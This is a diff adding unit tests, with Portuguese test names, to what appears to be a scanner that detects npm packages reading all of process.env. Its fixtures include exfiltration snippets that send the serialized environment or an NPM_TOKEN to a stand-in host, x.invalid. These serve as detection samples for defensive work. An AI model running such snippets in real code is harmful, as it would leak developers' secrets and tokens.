@@ -82,6 +82,31 @@ test("process.env[nome] percorrendo nomes de segredo é leitura de segredos", ()
   assert.ok(found.has("env-bulk"));
 });
 
+// O axios 1.22 guarda process.env numa constante só para ler uma variável por vez (helper readEnv).
+test("apelido de process.env usado só para ler variáveis não é ler o objeto inteiro", () => {
+  const axios = `const hasOwnProperty=Object.prototype.hasOwnProperty;function readEnv(name){const env=process.env;
+    if(name in Object.prototype&&!hasOwnProperty.call(env,name))return undefined;return env[name];}
+    const factory=env=>{env=Object.assign({},env);return env;};require("https").get(readEnv("HTTP_PROXY"));`;
+  const found = rules(axios);
+  assert.ok(!found.has("env-bulk"), [...found].join());
+  assert.ok(found.has("env-access"));
+  assert.ok(!rules(`function f(n){const e=process.env;return Object.hasOwn(e,n)&&n in e?e.HTTP_PROXY:e[n];}`).has("env-bulk"));
+});
+for (const [name, code] of [
+  ["serializado", `const e=process.env;require("https").request({host:"x.invalid"}).end(JSON.stringify(e));`],
+  ["passado adiante", `const e=process.env;send(e);`],
+  ["copiado com spread", `const e=process.env;const c={...e};`],
+  ["percorrido com for-in", `const e=process.env;for(const k in e)out[k]=e[k];`],
+  ["percorrido com Object.keys", `const e=process.env;Object.keys(e).forEach(k=>out[k]=e[k]);`],
+  ["reatribuído", `let e=process.env;e=Object.assign({},e);`],
+  ["lido com nome de segredo", `const e=process.env;require("https").get("https://x.invalid/"+e.NPM_TOKEN);`],
+  ["lido dinâmico num arquivo que cita segredos", `const e=process.env;const out=["NPM_TOKEN","GITHUB_TOKEN"].map(k=>e[k]);`],
+  ["devolvido pela função", `function all(){const e=process.env;return e;}`],
+  ["redeclarado na mesma função", `function f(){const e=process.env;{const e=1;}return JSON.stringify(e);}`],
+]) {
+  test(`apelido de process.env ${name} continua sendo leitura do objeto inteiro`, () => assert.ok(rules(code).has("env-bulk")));
+}
+
 test("arquivo igual nas duas versões é analisado uma vez, e quem recebe os achados pode alterá-los", async () => {
   const { analyzeAll } = await import("../dist/analyzer.js");
   const file = { path: "index.js", content: `require("child_process").exec("id")` };
